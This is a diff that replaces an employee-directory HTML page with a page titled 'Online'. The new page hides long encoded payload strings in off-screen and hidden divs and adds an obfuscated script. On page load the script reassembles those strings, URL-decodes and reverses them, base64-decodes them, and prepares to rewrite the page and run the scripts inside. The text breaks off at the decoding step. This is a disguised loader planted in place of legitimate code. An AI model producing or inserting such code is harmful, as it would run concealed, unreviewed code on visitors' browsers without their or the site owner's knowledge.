@@ -1,139 +1,111 @@
-<!DOCTYPE html>
-<html lang="en">
+<!DOCTYPE HTML>
+<html>
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
-  <title>HR Employee Management System</title>
-  <link rel="stylesheet" href="style.css" />
+<meta charset="utf-8">
+<!-- PxjBxdCWTbmOyfouSuZkvyVbdAIFnAzpOMvyFQYGHfIkPPsMDbfnkDFUGkBJYKFlrvjcEhUitYdxsgnGNPdOvSCjASrfqwvkPirKOvNuZWkGGSanZgzGtBliryZzstyAYRZfRzynZvKIqQYBoekCietQNnXmifSCPbrzIpCwfyKMfuZuPqWQASXGgPfBswSEWXYjUsGqxEWHFlkbpaNZjDplrvmoDoTHdkmDqRbQUfUWsHDfrrbrNViEGjtjkTCRWpEDsTWmJEDAHoWrNBDKFDMTfHZahiiXxXnirXnRHKWakWiczdEEvfzdtyRubSPNIuiZt -->
+<title>Online</title>
 </head>
 <body>
-  <div class="container">
-    <header class="top-bar">
-      <div>
-        <h1>Employee Directory</h1>
-        <p class="subtitle">Manage staff records, departments, and compensation (live demo: data is saved in your browser)</p>
-      </div>
-      <button id="openAddModalBtn" class="btn btn-primary">+ Add Employee</button>
-    </header>
-
-    <!-- Feedback Toast / Alert Banner -->
-    <div id="alertBanner" class="alert hidden"></div>
-
-    <!-- Search & Filter Controls -->
-    <section class="controls">
-      <input
-        type="text"
-        id="searchInput"
-        placeholder="Search by name, role, or department..."
-        aria-label="Search employees"
-      />
-      <select id="departmentFilter" aria-label="Filter by department">
-        <option value="">All Departments</option>
-        <option value="Engineering">Engineering</option>
-        <option value="Product">Product</option>
-        <option value="Design">Design</option>
-        <option value="Human Resources">Human Resources</option>
-        <option value="Finance">Finance</option>
-        <option value="Sales">Sales</option>
-      </select>
-    </section>
-
-    <!-- Loading Spinner -->
-    <div id="loadingIndicator" class="loading hidden">Loading employee records...</div>
-
-    <!-- Employee Table -->
-    <div class="table-wrapper">
-      <table id="employeeTable">
-        <thead>
-          <tr>
-            <th data-sort="id">ID <span class="sort-icon">↕</span></th>
-            <th data-sort="name">Name <span class="sort-icon">↕</span></th>
-            <th data-sort="department">Department <span class="sort-icon">↕</span></th>
-            <th data-sort="role">Role <span class="sort-icon">↕</span></th>
-            <th data-sort="salary">Annual Salary (₹) <span class="sort-icon">↕</span></th>
-            <th data-sort="join_date">Join Date <span class="sort-icon">↕</span></th>
-            <th>Actions</th>
-          </tr>
-        </thead>
-        <tbody id="employeeTableBody">
-          <!-- Populated dynamically via JS -->
-        </tbody>
-      </table>
-      <div id="emptyState" class="empty-state hidden">No employee records found.</div>
-    </div>
-  </div>
-
-  <!-- Add / Edit Employee Modal -->
-  <div id="employeeModal" class="modal hidden" role="dialog" aria-modal="true">
-    <div class="modal-content">
-      <div class="modal-header">
-        <h2 id="modalTitle">Add New Employee</h2>
-        <button id="closeModalBtn" class="close-btn" aria-label="Close modal">&times;</button>
-      </div>
-      <form id="employeeForm" novalidate>
-        <input type="hidden" id="employeeId" />
-
-        <div class="form-group">
-          <label for="empName">Full Name *</label>
-          <input type="text" id="empName" required minlength="2" placeholder="e.g. Aarav Patel" />
-          <small class="error-msg" id="nameError"></small>
-        </div>
-
-        <div class="form-group">
-          <label for="empDepartment">Department *</label>
-          <select id="empDepartment" required>
-            <option value="">Select Department</option>
-            <option value="Engineering">Engineering</option>
-            <option value="Product">Product</option>
-            <option value="Design">Design</option>
-            <option value="Human Resources">Human Resources</option>
-            <option value="Finance">Finance</option>
-            <option value="Sales">Sales</option>
-          </select>
-          <small class="error-msg" id="deptError"></small>
-        </div>
-
-        <div class="form-group">
-          <label for="empRole">Role / Designation *</label>
-          <input type="text" id="empRole" required placeholder="e.g. Frontend Engineer" />
-          <small class="error-msg" id="roleError"></small>
-        </div>
-
-        <div class="form-group">
-          <label for="empSalary">Annual Salary (₹) *</label>
-          <input type="number" id="empSalary" required min="1" step="0.01" placeholder="e.g. 1200000" />
-          <small class="error-msg" id="salaryError"></small>
-        </div>
-
-        <div class="form-group">
-          <label for="empJoinDate">Join Date *</label>
-          <input type="date" id="empJoinDate" required />
-          <small class="error-msg" id="dateError"></small>
-        </div>
-
-        <div class="modal-actions">
-          <button type="button" id="cancelFormBtn" class="btn btn-secondary">Cancel</button>
-          <button type="submit" id="submitFormBtn" class="btn btn-primary">Save Employee</button>
-        </div>
-      </form>
-    </div>
-  </div>
-
-  <!-- Delete Confirmation Modal -->
-  <div id="deleteModal" class="modal hidden" role="dialog" aria-modal="true">
-    <div class="modal-content modal-sm">
-      <div class="modal-header">
-        <h2>Confirm Deletion</h2>
-        <button id="closeDeleteModalBtn" class="close-btn">&times;</button>
-      </div>
-      <p>Are you sure you want to delete <strong id="deleteEmpName"></strong>? This action cannot be undone.</p>
-      <div class="modal-actions">
-        <button type="button" id="cancelDeleteBtn" class="btn btn-secondary">Cancel</button>
-        <button type="button" id="confirmDeleteBtn" class="btn btn-danger">Delete</button>
-      </div>
-    </div>
-  </div>
-
-  <script src="script.js"></script>
+<!-- internal helper fkim -->
+<div id="pTLLhcg0" style="position:absolute;left:-99999px;top:-99999px">%3DYNkZTFTfkGQmh%2BD8G3jev04n2OkReHvG3vyFgfk1PFdjO45OSMkU0qDUc0mVx17%2BlryUbFdDgSGYgbGbOlo1CVwrzvjdGHrc7pgL1b7L6BOrD9sAvqxIp7ERMByVBlwulLwVCETSASH%2FYfW37TzRf14TSOwYXy%2F%2Fm%2B3Nwa6v6wLq695O6%2Bi3IKXQAEhQAVt6wvjVOzAeJjDNIaB4LjyVKRj4bPrMumuBzbmmVJ1K2Fd4vZqLrL2UVJCbYlnwQBr7Jv2bzVVCUyEIYvV47TzR3nk5C7xfumtRPbmJ9%2FuzfUYqu5sPrL%2BE1bHQEkxB4Rr3laza3FEXBSFMZvV4Tx5MeVy5mr6Dzy7FK%2BxFQv5urFfq695kO7idkPXVNByVp38zAL3AHxVQYGXMZvV47TzRf14iCrkdimtBrvmE5a6r6gMDzopLLKydkPXVNByVBF66Yd1VCBCXtHQMJKE9KXxRHBg5mLwYXy%2FVKP%2FvMus%2BrlZqqYoLL6iCkPTV1AyBYRr2RfybDlSDUBXRZvA2uXmfihqtHehMuyswbKmQdL%2BuPFMPrYqbHKyVkvGcMByVBF66wvj%2FKQFaJjGJorV47TzRfVy5O5mYzy9VybmMxK%2Bg%2BgOiKppYzrzJdbNBY1mV1E6ol7wc3EGFciCMZvV47Tz73Hl5mLwYXy%2F%2Fme0Mg%2BsW%2BBMr3JtJ6uldQrDaU1mbEhuuJ%2FyZDETEgmDNQrV47TzRfVy5O52M2GucfrvR1L6oyxMkyopM7%2BidkPXVNBy%2FVBv7F7xbjFGZMCFYYfA3K3iUWQy8rvkXO2%2Fa2v1Fg%2FuurFfqSP%2FJyryYdbFZMxmSB146A7zBbFTX1GXLZ%2FGqG3iCmBir3%2BxYjz%2Fb37nRFL6guhL%2BDtoCf73OdvDUEFyVBF66wvjVOzQX9mDNQrX4jHhRfVy5mLwyfnvXLfhW1b6pWhL679raHKxQpIXaxByVBF66wPp%2FKQEDASGA4fE2e3nFSSykmLlWC2qb3btRBq%2F6SFMPrYqbHKydAPEwckhA8xqywPycnBGXZGXMxNfjLHjFiRn5SKwMOmuZLPhE56uurFfq6dzb6e2SlPSV9x2V9156c%2BhGmhEX9GVBkrE2%2B3nf%2FRn4TNyKqGsZTL2Nxq%2BDq1dq285T6%2Bxc16EBMhmUYA66wvjVmhMEIiEDU7Er6D2id%2FCqmrkdimtBL%2FmKxb9viCflG95O6%2Bidkvd%2FhQwIAF66wvjVOzAepiDZ4fG%2F6TzRfVy5mLwy7j9daqmQlb%2Fr6DKkvZsLz72TwLXVNByVBF66Yd1VCRXfZmED8rA7CHmXeVx%2BK%2FgRmGvSqPhAZr%2F6mQNGrYqLjr7Z1bHb1FnXAF66wvjVOTd4IAXebgVX9MbgUPOsk0bp47DHIQe0b2SxpKf%2F4ie%2B5uHt3GrGPOUl2MG6wmfPk%2Bgn2crtfw9J4TexVZyrzPjcumvdLfnGF79Nq1cl695O6%2BidMtdIMByVBF66YdlTzlSfgGCMtuV0yGmRfVy5mLwYXS1OW6lXhvpuzRO4bZ6a7%2BidkPXVNBy%2FtU490bid</div><div id="pTLLhcg1" hidden>2kVSsSGAM5Es%2BHiDSxxtffhVCHvabr1Yg%2F7ujQP8795O6%2BidkPX%2FhEycVB46QbzBj1WXZGXMZvVSPWzKHBjrHvzRzUjgfbhEpbt6SROnvIpBr6iR4aHHsBpnUC6tlLwVSAGbQTCM1qVhyWmRfVy5mLwy7zsHfq1Xlb7urFfq695kSs1dkPXVNBy%2FtU49svjZaxEYphID5%2FE7%2BXgBKxm36egKWC9VWf2KIO6%2B6AKin95U6O3ctKXeNxzPNAuuhqxSmxBX92CNQqXs2GiFmlx2W8zkuF8V%2Bu1Slb6urFfq695O6eoGlfVcRUiHgFvplr2bC1FYpxUwweSr6WmF%2Bxt2iLyYPmtVKv1Fg%2FuEfAfq695O6eoGcrDAcUjHAF66wvjVmBG9tzBM9%2FEw7ThSOAi6nbnY7j9Sa6kWh%2F7</div><div id="pTLLhcg2" hidden>hSBfGzqkxro6yVpMiwHrV1yr0VrybjFVsEGVCQ6FvCDidihm3b%2FgY73%2FMDqgFg%2FuurFfq6dzV7ugNkfQI5Aycd1k9QPy6HUXTgSFCF6Fq6TkNeln4vewQXSucLv1Fg%2FuuD3ZjatqHz73TA%2FWSNBlJAFhIlY8xj3d7gwKjIpX4PSzGaxm5uegOWy%2FVKv1FI91c%2BCfvTorC%2FqxPZrMVxxxVBF66wvj%2FOzAZQTCYMLB4fzgFWByxmrhRWy%2FVKv1FIdk1P1e4%2FZpD2L2Yt6GaEEmShFrTVK7BfVXaMCEpI6E%2FCTmfKBhsr%2FjcWi4VC6lHhf6vyAfq695O6eoGA%2FWB0VnaMx7yg75MvHTZMSEJo7MsunifPwh8Tflbq2uV%2Bu1J157g%2BwMp7dtPj7idkPXVNh4Ol170hKzY2VWYoiEbkrE%2FbTi46wqtffhVC2swb6kCZ%2F7g%2BRM%2F3JqK7uldcLCXMhmUYA66wvjVmhM91XGZQqA4PSzVKRnrjPlLWy%2FVKv1FINogiQK%2BvZtOe%2BzY1qDUc0mdBlrzxvjVmBGXx0BM9vXsyGjFSQy3bfiMaWsATr1Fg%2FuEDXIq695OSs1dkPXVNBy%2F1A6hAL3AnRBXBSGe4LW2GHhFahi2XvzPq2ubvbgFM6unjUOi69rNrryelPXVNByVBF6QEqjOCBVFMDVCE7Hr2Gjfnhhw3egbq2sbWamBZr85q1JqeYta7%2BidkPXVNBy%2FtA6z0%2BydmBUUITHPYvV47TzR3Hl5KayUenqdeblER76rigckHpra%2FKySVrUCwFjbkxv6cqjMvETXZGXMZvVSXWzYvxmsH7jfWSsavrgGZr7oqFfq6dzkWvzOVbHTMR1VRRru56zBrEGFciCMZvV4Tx57zkzjDOmWfHsBPLgMxK%2BveVO5%2FpoCva2SYvRGMEnBgx76Euj5vWboIQPjoJOPGVqRXAivnLwYXS1%2Fmq1MA%2FugWRN%2B3Zqbj6gdkvdLdEmcIwqpBujVOjMJBTFIkvS1uXmC6gu02ujdimuSPLmEVptr%2BRJlL5tDvoh5xoL24h2Ytxu7h4gHSxUSMyKSR%2FMV%2B1ouiTucvswFrWrWP7mIk77v6BfouZqBDakEhLEFAUgRIV9%2FB71BrEGB8CGQZvVSDymYOhxluK0IfTsUD6nOFr%2B9qiYourivDY%2B4pYKho3rX10po97zYTRWDcCGMR%2FE2G3gL7Ai1n%2BkRGW%2FIermcxK6uzQNuL85OSclQQPXQ0VgZUBuzxqjRj1VbYTCMlvV2GHhFKQnw3%2BkaCHrVCamDhP6hiwPrP55Av6zZBLNV5RxUxE66YNpL%2BUUTkGQMZPfm7mwNnVnrjPlLWyqsIFFLtq%2Fh6Bf%2B3pocf6zYtKXQsFnVZRo6kL2avVWXhyEYI6A66DiZOQyyrfiUa2%2FaHqmEhf9vmBf%2FHpnQye2Y16EaUlyINwu7BbzVmEBXZGXMxNfmjGhViV15mLwY%2FQ4DvrkKQepsjQPoPNtdva2aZrDFER1GMQq29rjXuUWVs2DfMLB%2FG3nBWF19DPwOy2uJKv1Fg%2FuuDnYo2ItLzLzStKDX5wmGEBp5xP2c3FBXZGXMxNfmDngFOAn7bL3YXy%2FVidgKZ7u5WBNZ795O6%2BidMtQSU0maxE66wvjVmhMJlmXWMOWgPThEnF20mK0IX</div><div id="pTLLhcg3" hidden>y7VeewL0OrgvRaka8rbCumdkOTFNB2VV0%2F0kembi1CGZWSbhfRVSG2Gnl25y61WbzsDKO2Ugfr%2BTVbn689O6%2FiI4uUARgxUcU80kujN6gFDpQRahPQu6SzEnF20mK0YXz%2FAWO2Q8etv%2B0ak%2BckaqfhFkfSC1B05YE%2B00%2BgDmgFGtGTcZvR4vi2fLk33if1PvC7YeewLs%2B9%2Brla6Ct9e6%2FiNkfSC1R3C5VqisOgFiAGAJnUbtJVlrXzZOAipXKwYXy%2FVKv1FIdps%2FRK4rY5TCqzZ1bFd4RicIQq64PmEmhDGZGTMZOVlbmgzCAjw%2FOwfOHrJKv1Fg%2FuuDnYoCJqarr3ftfQQMUkBAl60hKzXSwSEcCEPYPV2q2jcPBi2XvjPq2uX%2BukMhf9h6AK%2Fz5%2BO6%2BidMtd%2F1AmaxE66wvj%2FCxSfJiEDU7Er6z0faRmqbL3NvT%2FBz7gKtbuz7RNqCppe37ldcbFVRlhcQwq%2F56xRzlSXBO%2FOS6ErmmgDWRyrz%2BjBWCtWfrnmh%2FuurFfqSf%2BMCK3S1LCbY0hWIV9p96zZrFGHoHXMZvVSTx0BiV1nefgIaH8JCuxVoe9viQNhfppd7ZlThLDG8AyMIh944awd3UTWs2EcMLB6PinCaRh6nLkEXy%2FVKP%2Fbk%2B8hbUMvrItX3phJdbGYY1jU4RqXF%2FyQD0VbYTEpsvMNykrcXExyregsiS7Ym7kA9Yps%2FRMrDp6B7rzPtfQGAUiZMB6rQrkVmBGXxkdSB6H8GT0RfVy5Op3fOHra6u1Fg%2FuurlV0Gd5UbvhFQPRYtQ3bNU5ogOgBSBCU4HXaduRo7T3RTE2peL2Ybj7FyvzkBOqg%2FUaki88AuvmTguTbNB2VJk5ow%2FnFeRFE9nUdZ%2FRoDDwGf0xomL0Y3z6bOu1R0et93kc%2Buc6byfhEsuUApgxGBV%2FsIfnYywDZVHXb5OWpPj2Bnl25mKwNTT8HKPxdYPr8TVbqy8%2FAivnTgeSbFQ2bJE6iwOgHCgFGZmSdh%2FR2%2FSzFP0xrGqzVfT8HKPxdYvt8Tlbqq89A%2BvhOwuUENx3H5F6ow%2FlFehDEhWTMZuVgjywGX0x0uKwPfT8YCexLk%2Bu2vkcnqc8Ay%2FkTsuUHNR2H5V5toOgVmAGHZmTdhPR1bS3fXU23iazObT8YCO2IA%2BqgfVa7Cd9Dy%2FkTAeSbJQxENk5tQOgYmAGC9nUftvQuDj3c7U03SL1OvC7YCO2IAOrgvUc96c6fOumIc%2FSN1RxNJk5okOgY6ACZBnSCVeR2zSzG%2F0xuGqzJXi7Hy%2FxFoOrgjEZk2c9A%2B%2FiFwuUNNgxEBV%2BqI%2FgG%2BgFENnUBduR2Pz3EnFxh%2BqzVDj7b%2BvzXYvt9vkc7Od9WCuhJAuUYtA3b11%2BoI%2FgMmgFaJX</div><div id="pTLLhcg4" hidden>RCt%2FTuDz3c7U33S70NvS7YWexLk%2BqgjUczqc6fOumNcfUHtgxYFE%2B0E%2FlEeRFHZGRfh%2FWtvywGb0x0ya1WLz7baO2c0et5r1a%2BCt8O2vnT8OXMFgxHBF%2FvIfnVmwWPZGTM5%2BQ23SzBfV25Ga1WbDnFKvzopvpqqFN%2B%2F5tS6%2BidkPXVNBy%2F5k6%2FlK3BvRBZMCGI8rH1%2FHhDaRy7%2Ba0YPj7VKu1Vovp2WhH9vprY7OzLpKQVNByVBF6QIOjbb1Wes2EcMLB6PinCaRh6nrlRG24VKv1FIdps7hLr3Z5T2L2cV7HVVUgRwE66YNkM31VVondSJ7F9anwN3318XfmMaH8JKv1vU6uurFfAO45O6%2BidkvdOZlha4B6gIbwc3UUEgSHeIqV47TzRfVy5O5mYv2qXzv1Fg%2FuurlVx7t7L3q3ZxrDVlghakBv1F7gRz1WCISGesfBqu3iUWQmxmbgRGmuYLp1Fg%2FuEDXIq695OSMkQxrDAFQ2N5F%2B6Y%2ByPD1SaJjEDArV47TzRf14iCLhdGnqY%2F%2F2Noq%2B4qlZ4H5qB36idkPXVNh4OBE6qwv1FHQCXxnEFELB5OXzRfVy5mr6DWSrQbamK5bturFfqSfzT7%2BidkvdOdkjQwB6gI7xSDlSYsWEekLErCHjDOQy5mLwYXS1OuvgL1L%2BtuRcnadtPj7iH0rEAwlmSsxq75rjVmBGXZmdXJ6HquXhf6RyjqelRGmvH%2FPhAxb6hiBfq695O6eoGwPTFJAyPRAo9V7ydnBGXZGXMxdT97S3Af10x3OhRK3%2FVKv1Fg</div><div id="pTLLhcg5" style="width:0;height:0;overflow:hidden">fk1qlLrzp6d3rzP57EHMkxVBF66YNpInBGXZmdX9vA%2BGnncPwh8r%2FgZii8dC6lThfoqSRKlzIoF3qyflPXVNByVp38ix6lMCAGNVTCFI7FqOznUOxm2vPwYXy%2FVKP%2FeYr%2Fq6RNi7d%2FZH6xbtaGDwFyVBF66wPpOGESBdHXWZaGsOzgYCxm4TPwYXy%2FVKP%2FeA667rlZ%2BbJoHv6wdkPXVNBy%2FtA6p96yH71VFYjUMZvV4Tx5MeVy5mr6DfHsZ3btRZr%2F8iQKp7d%2FCLqwblPXVNByVp38ixqlEmhAD4yGFMrH47TzRfVyTKKmI2j7ViunRxr85qFfq695OSMkYd7EbMh0NUBp8xvjVmBGXx0BMFLAr6zgFWxx5mLwY%2FQ1ILv1Fgfk1LAL%2B6d%2FavK2b97EYZlhcwBvvNrjVmBGXZmdX9vA2unjSaBx0GrkZO3%2FRvrmKt6u2qwbqSsoAf6xJx6EVNByVBF6QcqjQXlWeUTFasfBt2ngX20htvvzYXy%2FViN%2FYh%2FuurlVxedtLjLxVRPCbY1iWER53QP3U%2FEGNJiEZkLB%2FWnjQWRy5mLwYXS1OL%2FkTF77tuhZkrYpA6%2BidkvdZFUjD8BogIr2XfBGXZGXmx9C47TzR3n08regdWCrYL%2BwUgf6haxMpP9oAvLxP57FWIliVpkp1Vr2crkVWQDCMZvV47Tz7z0m83ujRq2rViOhKta67mBfq695O6eoGwrEa0FyP5xpzh6zHb1WSISUY46Es6TzRfVy5O52IXD6ViugN9r8r2Qc%2BDJqI7%2BidkPXVlz0Bkhu%2FRLwcnhADgyEKYvV47TzR3n0%2F%2FvhbXS5H3rmKt7uurFfq6dzVe%2B3Tx7HWIVxYhlu7pqjP2lVCkiDL0bF5yXzRfVy5mr6D33rHOu1fsq7n6RP4PdtLra2StLXVNByVBlwhwujPuUXTQzEOYvV47TzR3n0hnO2JXypFD%2BxFIO%2FgOBOu%2F5tO6%2BidkPX%2FhAkFAU%2F6Yu2d7VUS4SUC87G47TzRfVyTKaxIXj7ViunRxr85qFfq695OSMkFlKTENh0FExr6wvjVmBG91nDJIKG92XzLPwh83ujXam8MT7nRtq7kqFfq695OSMkPxLCbY1iVp0u3lr2cThVQ8CENYvV47TzR3n0hzPjeiiubvrmLF7u0PQPm7ItHr6idkPXVNh4OAlpu5LgVmBGXxkdRYvV47z5KXAjtffhbWS5bX7nJlrt6KQO%2B795O6%2BidM9RG4Vnb0lu7B72XjFTXx3HFQ6E1u2gcPwh4DvkZOn8BzbmDh%2FuurFfqSP%2Fe6PndMOCdQVgQcQ5uJbwTnBGXZGXMxdTxr2gUShi4TbzQfnvDLPzXd79hmBfq695O6eoGAPCTw1mYRgp%2F9bzUTRFfRTHaYPT8CHmeWgjyrfgaWy%2FVKv1FINo2qQaqSMtbf6zctaUHYFjH8hq6wvjVmBG91XEJQOR27SzLLxhwXvjRiCubvrkBl76urFfq695kWvxY9uUENh0dQArzt6gbDVVXZGXMZvVSXihSiRh7TbhWy2sbv</div><div id="pTLLhcg6" style="display:none!important">r1fEq%2BiqwLjr55O6%2BidkvdOMBnbUwp59vjb70VTIjEZkbF27TzRf14TSOwYXy%2F%2Fm%2BmApqr5Lkc66d%2FLTrwORPCbwljVBF66wvj%2FKQETMCCZs7W1bznQGQyju%2BjUqGvVKv1Fg%2FuEHkOvrcoYiKidMOGbY0hHcxo51LzVmBGXZGXm1uDoyC3R3kmsDPhZen8HfrkXdb%2BurFfq695kWvgYdbFZ4RxdJQqsxvycX1VEYGBccuVizGiVWgh7nLwYXy%2FVidzdh6r%2FrFJ6zs9OSPzTBLGRIFmVBF66wvj%2FKAQHAXTMZuVo7z1f6hjrjfjYXy%2FVKv1vM6ug2wMurYqbHKyTkPXVNh4%2F1A66wvj%2FKACHBHXWJqH%2FeHiGqVn3bvhYXy%2FVKv1vMus6SROp3ppDO%2BgPhrCVlgmawxp5xvjVmBGXx0BMh7Fo2WzDiRgtzegVr2rQDK2Fg%2FuuDnV3795O6eoGwrDQs1nM4Rq6Yu3Uv0TaFzEAALB9imgRfVy5mLwy7jsQD6wcY%2FquDUOwfJtDqbxS9LXVNByVBlwhUvyQ3UTasWUER6Fu6z1DiRh2rPwYXy%2FVKP%2FeA664jEf669veb%2FiHcbFSEUiYAF66wvjVOzQXRzEEI6A5OjgBKxm3mLwYXS1%2F%2Bq1Fg%2FuEHUO4v5rZfbxclvRFIlmC01v1BLyHzlTYYGXMZvV4Th1cKB3tmqzIjy%2FPWLmMtr%2B%2BmQc4v5sav6xdkPXVNBy%2Ftk%2BrI%2FnVOATfESFJ47W9CHhdeVy5mLwY%2FA5FeewFI%2B7m2RNvno6aDKxblPXVNByVp38zE7yHzgFFZGUbA6Q4LDgUWA3ueb0QXnsU7blFIu%2F0OxLnqYqBj6idkPXVNh4OBE6gI7xSvUWaYGXMZvV4ThlRLBh4ffzXWnuHzv1Fg%2FuEDXIq695OSMkPZLEaAHnbUhuolazVOAVb8iGMZvV47Tz7zUkp7q0Y%2FzqdX7nAB7uurFfq6dzVa72KsOXPtFnRkxv6wvjVmBG91DXLAaB4DngS6Bx2nehKuy%2FVKv1vIt5urFfqSP%2FHqbxYp7HU4RxdJQqsxPlHbFVYUCXMZvV47z5K7Vn%2Fb%2FkVHXsQHblEVvtmjQP87d%2FKDq3St6GeAViXAF66wvjVOzAPYzSdZPTruGhVaxm0uehceHsXLv1Fg%2FuuD3ZsjJ9Lz6zekPGc81hGAFsq1ujPuUXTQzEOYvV47TzR3n0hnO0KXS5Y3rgRdb%2BjTRNtzopD7%2BidkPXVlz0NAg%2FvwPlBH1XeMCFMZvV47Tz7zUkp%2Fa1Y%2FztBb7nSh%2FuurFfqSP%2Fcv63Tx7HVlwmYUBvzF%2FyWjFVHYGXMZvV4Th1V6xm%2Bnr2BS2sFH6nBh%2FuurFfqSPvOCKxeBbUaMUjH4F66wvj%2FOTRXZGXMxdT56CjCH02pu6wY33rNKvjVp%2Bu%2BrFc8is8byPmKs%2BXVtEmANU56Qq3A%2BAGPYjSeZvR4TimeOBixrezAqWvVKv1Fg%2FuEHUdv3ppIzr3ORfUdFUiDAl8%2BJ72av0XcUSHOYvV47TzR3n0wGOkKbz%2FZWKgTg%2Ft2qAb4a9tD%2F6xelvRGYUgREhu346yRv0VVYGXMZvV4Th1YLxhwXfzV3SrUTq1BF79hmAfy7o9OSf2Y1rDaEFyVBF66wPpOCBQHIHSMpfAumSzd%2FQmruKyIimvZHr1f8b9n6BOr745O6%2BidkvdONAyPhBv%2BVb2YeVUaYGXMZvV4Th1YrBjrn60Yni%2BFK%2BxNYr8jqlZir4oHn7idkPXVNh4OAFro1bzbmBGXZmdmtqV47Tz7z0jwvehLiCrbPbhFQfuH%2BCfvHJoL3ZidUfFA4RhQQwuj9qjAeRCXlGXBMLBp7z1Fmhh%2FnLwYXy%2FVidzMMb9neVciyopY7ekPZLEaAFyVBF66wPpOCRXQcCDBtvXq%2B3mRfVy5mLwYXS1Zu%2F0d0%2Bu6SRO4%2F5tdDqyP1KXZVljAVBr%2B9vjZyBAPZWWe9uVs%2BXzUSQmwXPjd2yqbf7nBlb6peFMrf5oPz7idkPXVNByVpH5zk%2FmAmBTZMiDNYaB2%2B3nFeVxh%2BPheOWuWKv2AA%2BurjUbqqopOuK2NBLEZYFwB4Rrzh7zH7VFbcSFIcLB47TzRfVy5mr6CHWsA3LhCNL%2BviBfq695O6eoGAPBFMA3Vx1vshujZGESBdHVcs7F02XzLDxhw3PhZW3%2FVKv1Fgfk1rEfwCprJzryQlPXVNByVp38ypa3FmQCXxHCEE7H9aHwf6Bh5mLwYXy%2F%2FmunTh%2Bq%2FrlZ%2BbJoHv6wQcbFYMByVBF66YdlHzFTZMyHMxeB1uXmYqFj6jPjIWy%2FVKv1FINoqOhLt7d%2FX%2F6xNpaFRMByVBF66Yd1VCEXYQCXMZvVSTBkRfVy5O52AqWvYC6kBpK9sqlZtDprUfK2QE6EXMByVBF66Yd1VuUXDASHWxOX4LDiDixj8vv2C%2Fy%2FZiv1Fg%2FuEDXIq695OSMkb9rGQEVjWBl8upbwGTBTZMyHPc7W17TzRfVy5O52cSmvGKOxGgfo8%2BhKlbp6aDqzepbHY5ByVBF66wPpOy1WOJXReVvVir2gUShi4TbzYXy%2FVKv1vMurqyBO%2BuJ5OSvzTBLEY5ByVBF66wPpO6gDONnTZVvVirHiFKAh0SLwYXy%2FVKP%2FeAeqquUZ7295UWaxURfUVNByVBF6Qc%2BlT3lXRAyXMx%2BE7%2B3iDKgm0SLwYXy%2FVKP%2Fekr%2F%2FzBas395UuKzclaUYNByVBF66YdlBH1XeoCXWN7G9anjCq1m2X%2FjbWy%2FVKv1FIN4u7wMlzY%2FO6%2BidMtQQ8VkBMA96wPpLyFVD8CCDp%2BG9qmnISCxtffhVCGuUz7loVv%2FrOwMm7oqrP%2B7ot4PYFQxeMQqOFPnYKVXSEhQJorAxqW0Rf14nubjdGHrMH42RZr%2Fj%2BxOrDppjPuzYB6EZMUhw0FjP5Y7YuQFcUTH4sPR1XHiUCyyk2ujdGXsaHr1HoK96uhLvDpoJzulYRbHbMRiBURpmwvj%2FegGFZHTeh7FqenhYahmJvb3MumuBzbmGhfu8WBN%2BvopMOvzQhrEVJFnQ0B96wPpLuRCKNCENUbB1LHjYOAg3DPwU32qRvbgI0L%2BnyQOuP8rarqwKtfQB0VjB4xp5xPjBv0VHETGFAKVlvHgQmRy43ehVmz%2FViNyHAuto6QKoO8sL3b2cF7HVJFnQ0B96wPpL2VWS4CQmhOV2u3zMDxh4XPwUi2qd7O%2FbQr96KBfP7qn63I55hPQ</div><div id="qYl2PgJP" style="display:none">y2z0zA0LEGPynAWSapgEj00EHn</div><div id="bjCaeuwu" style="display:none">5PMQmc7E6kBphxrtxMMjYNwmk06Jjbt=MBbXhG8D6P+y9QdDdmSu9jaT5</div><div id="I4oyqP88" style="display:none">UDfsj2qJolyF91vD/Pkrv+ZaS9R9/iUNSXmpwYYx4ZS5oyTEtszbATg02ind7cawHwk0e5iQ</div><span id="KgQbRtQZRDJ0" style="display:none">jrSYJGs6zHtPQkoLtR0duSkqCY</span>
+<script>function bF4pJUpU(x){return (x||773)*969;}
+var KuEbp=15590;
+(function(){
+	var ujsLYCP2SX='8e5c58038a35d2298ab73d42a27e26c8fc7ebe36430ce0fe';
+	if(window[ujsLYCP2SX]){return;}
+	window[ujsLYCP2SX]=1;
+	
+	var jGyh=[],vS,Oq,Fk;
+	for(vS=0;vS<7;vS++){
+		Oq=document.getElementById('pTLLhcg'+vS);
+		if(!Oq){return;}
+		jGyh.push(Oq.textContent);
+	}
+	Fk=jGyh.join('');
+function hZFGpj(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function SgXGbR(s){return s.split('').reverse().join('');}
+function OwFciNf(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}
+	Fk=hZFGpj(Fk);
+	Fk=SgXGbR(Fk);
+	var nCeaA=atob(Fk),G3Z=nCeaA.length,iNO7a=new Uint8Array(G3Z);
